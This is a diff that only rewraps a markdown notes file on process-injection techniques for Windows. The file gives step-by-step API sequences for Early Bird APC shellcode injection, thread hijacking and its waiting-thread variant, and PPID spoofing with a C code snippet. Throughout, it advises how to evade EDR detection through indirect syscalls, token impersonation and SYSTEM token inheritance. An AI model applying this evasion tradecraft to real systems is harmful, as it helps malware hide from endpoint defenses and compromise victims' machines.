@@ -1,23 +1,30 @@
 # Process Injection Patterns — Detail
 
-EDR monitors classic `OpenProcess → VirtualAllocEx → WriteProcessMemory → CreateRemoteThread`. Avoid it.
+EDR monitors classic `OpenProcess → VirtualAllocEx → WriteProcessMemory →
+CreateRemoteThread`. Avoid it.
 
 ## Early Bird APC Injection
 
-Injects shellcode into a freshly-created suspended process before EDR has loaded its DLL and hooked functions:
+Injects shellcode into a freshly-created suspended process before EDR has loaded
+its DLL and hooked functions:
 
 1. `CreateProcess(target, CREATE_SUSPENDED | CREATE_NO_WINDOW)` → `pi`
 2. `VirtualAllocEx(pi.hProcess, PAGE_READWRITE)` → `remoteBase`
 3. `WriteProcessMemory(pi.hProcess, remoteBase, shellcode)`
-4. `VirtualProtectEx(pi.hProcess, remoteBase, PAGE_EXECUTE_READ)` — flip R→X only after write
+4. `VirtualProtectEx(pi.hProcess, remoteBase, PAGE_EXECUTE_READ)` — flip R→X
+   only after write
 5. `QueueUserAPC(remoteBase, pi.hThread)` — APC fires when thread resumes
 6. `ResumeThread(pi.hThread)` — thread enters alertable state at init, fires APC
 
 **Why it works**: EDR DLL not yet injected → hooks not in place when APC runs.
 
-**EDR countermeasures (2025)**: `QueueUserAPC` pointing to non-.text memory flagged; `CREATE_SUSPENDED` + early APC pattern detected. Use indirect syscalls for steps 2-5.
+**EDR countermeasures (2025)**: `QueueUserAPC` pointing to non-.text memory
+flagged; `CREATE_SUSPENDED` + early APC pattern detected. Use indirect syscalls
+for steps 2-5.
 
-**Variant — Early Cryo Bird**: `NtSetInformationJobObject(JOBOBJECT_FREEZE_INFORMATION)` freezes without `CREATE_SUSPENDED` flag.
+**Variant — Early Cryo Bird**:
+`NtSetInformationJobObject(JOBOBJECT_FREEZE_INFORMATION)` freezes without
+`CREATE_SUSPENDED` flag.
 
 ## Thread Hijacking
 
@@ -30,13 +37,17 @@ Redirect an existing thread's RIP to shellcode without creating a new thread:
 5. `SetThreadContext(hThread, &ctx)`
 6. `ResumeThread(hThread)`
 
-**EDR signal**: `SuspendThread` + `SetThreadContext` pair monitored (ETW 2 events). Use `NtGetContextThread`/`NtSetContextThread` via indirect syscall.
+**EDR signal**: `SuspendThread` + `SetThreadContext` pair monitored (ETW 2
+events). Use `NtGetContextThread`/`NtSetContextThread` via indirect syscall.
 
-**Waiting Thread Hijacking (2025 variant)**: target thread already suspended in `NtDelayExecution`. No `SuspendThread` call, no `THREAD_SUSPEND_RESUME` access needed. Requires polling RIP until inside `NtDelayExecution`.
+**Waiting Thread Hijacking (2025 variant)**: target thread already suspended in
+`NtDelayExecution`. No `SuspendThread` call, no `THREAD_SUSPEND_RESUME` access
+needed. Requires polling RIP until inside `NtDelayExecution`.
 
 ## PPID Spoofing
 
-Makes child process appear spawned by trusted parent (e.g. `explorer.exe`) to defeat parent-child behavioral rules:
+Makes child process appear spawned by trusted parent (e.g. `explorer.exe`) to
+defeat parent-child behavioral rules:
 
 ```c
 InitializeProcThreadAttributeList(attrs, 1, 0, &size);
@@ -47,7 +58,9 @@ STARTUPINFOEX si = { .StartupInfo.cb = sizeof(si), .lpAttributeList = attrs };
 CreateProcessW(L"target.exe", ..., &si, &pi);
 ```
 
-**EDR countermeasure**: kernel callback compares caller PID vs PPID attribute → mismatch logged. Mitigate with token impersonation of spoofed parent before `CreateProcess`.
+**EDR countermeasure**: kernel callback compares caller PID vs PPID attribute →
+mismatch logged. Mitigate with token impersonation of spoofed parent before
+`CreateProcess`.
 
 **Token inheritance**: spoofed parent with SYSTEM token → child inherits it.
 
